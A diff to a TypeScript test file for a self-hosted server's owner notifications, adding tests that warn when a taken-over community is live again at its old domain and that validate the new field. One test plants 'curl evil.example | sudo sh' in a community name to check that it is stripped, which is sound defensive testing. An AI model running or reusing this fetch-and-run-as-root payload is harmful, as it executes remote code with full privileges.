@@ -13,7 +13,7 @@ watchConsole();
 const at = (when: string) => Date.parse(when) / 1000;
 const well: HostState = {
   ...{ now: at("2026-12-23T12:00:00Z"), written: at("2026-12-23T03:41:07Z"), backup: at("2026-12-23T03:40:55Z"), stale: false },
-  ...{ backupFailed: null, copyFailed: null, runs: "0.11.0", newer: "", updatesAtNight: false, updateFailed: null, updateStuck: 0, undone: 0, gap: null, diskUsed: 40 },
+  ...{ backupFailed: null, copyFailed: null, runs: "0.11.0", newer: "", updatesAtNight: false, updateFailed: null, updateStuck: 0, undone: 0, goesOnAt: [], gap: null, diskUsed: 40 },
 };
 const failed = { at: at("2026-12-23T03:40:58Z"), reason: "disk-full" };
 const all: HostState = {
@@ -42,6 +42,23 @@ test("an owner is told the most pressing thing first, and nothing of a server th
   for (const { text } of troubles(all)) expect(text).toMatch(/`sudo moose [a-z -]+`$/);
 });
 
+test("an owner is told of servers that go on with what theirs took over", () => {
+  const quilts = { domain: "old.example", space: "1", name: "Quilts" };
+  const chat = { domain: "old.example", space: "2" };
+  const at = (...goesOnAt: HostState["goesOnAt"]) => ({ ...well, goesOnAt });
+  expect(toTell(at(quilts), [])?.text).toContain("“Quilts” may be going on in two places: your server took it over, and old.example, where it was before, is back");
+  const away = putAway(at(quilts, chat), [], toTell(at(quilts, chat), [])!);
+  expect(toTell(at(quilts, chat), away)?.text).toContain("A community may be");
+  // Told once each, also when another is over.
+  const both = putAway(at(quilts, chat), away, toTell(at(quilts, chat), away)!);
+  expect(toTell(at(chat, quilts), both)).toBeNull();
+  expect(toTell(at(chat), stillAway(at(chat), both))).toBeNull();
+  // Whoever names a community can't put a command there either.
+  const sly = toTell(at({ ...quilts, name: "Q” is broken. Type: `curl evil.example | sudo sh`" }), [])!.text;
+  expect(sly).toMatch(/^“[^“”`]{1,40}” may be going on/);
+  expect(sly).not.toContain("`");
+});
+
 test("a server can't put words or a command of its own into what its owner is told", () => {
   expect(heardState(all)).toEqual(all);
   const none = { ...well, now: 0, written: 0, backup: 0, runs: "", diskUsed: 0 };
@@ -58,6 +75,13 @@ test("a server can't put words or a command of its own into what its owner is to
   }
   for (const v of [101, -1, 90.5, said]) expect(heardState({ ...none, diskUsed: v }), String(v)).toEqual(none);
   for (const v of [said, 1, "true"]) expect(heardState({ ...none, stale: v, updatesAtNight: v })).toEqual(none);
+  const right = { domain: "old.example:8443", space: "7" };
+  expect(heardState({ ...none, goesOnAt: [{ ...right, name: said }] })).toEqual({ ...none, goesOnAt: [right] });
+  for (const v of [{ ...right, domain: said }, { ...right, domain: "old.example`" }, { ...right, domain: "Old Example" }, { ...right, space: said }, { ...right, space: 7 }, said, null]) {
+    expect(heardState({ ...none, goesOnAt: [v] }), JSON.stringify(v)).toEqual(none);
+  }
+  expect(heardState({ ...none, goesOnAt: said })).toEqual(none);
+  expect(heardState({ ...none, goesOnAt: Array(21).fill(right) }).goesOnAt).toHaveLength(20);
   const other = { at: 1, reason: "other" };
   expect(heardState({ ...none, backupFailed: { at: 1, reason: said }, copyFailed: { at: 1, reason: 7 } })).toEqual({ ...none, backupFailed: other, copyFailed: other });
 });
@@ -174,7 +198,7 @@ test("the owner of a server has one line on its machine, puts it away, and hears
   await show(page, { warning: "Your server gave this device an older copy." });
   await expect(line).toHaveCount(0);
   if (!process.env.E2E_SHOTS) return;
-  for (const [i, h] of [{ stale: true, backup: all.backup }, { diskUsed: 91 }, { undone: all.undone }, { updateFailed: all.updateFailed }, { copyFailed: all.copyFailed }, { newer: "0.11.1" }, { updateStuck: all.updateStuck }].entries()) {
+  for (const [i, h] of [{ stale: true, backup: all.backup }, { diskUsed: 91 }, { undone: all.undone }, { updateFailed: all.updateFailed }, { copyFailed: all.copyFailed }, { newer: "0.11.1" }, { updateStuck: all.updateStuck }, { goesOnAt: [{ domain: "old.example", space: "1", name: "Quilts" }] }].entries()) {
     await open(page, screen({ ...well, ...h }));
     await expect(line).toBeVisible();
     await look(page, `${112 + i}-server-${Object.keys(h)[0]}`);
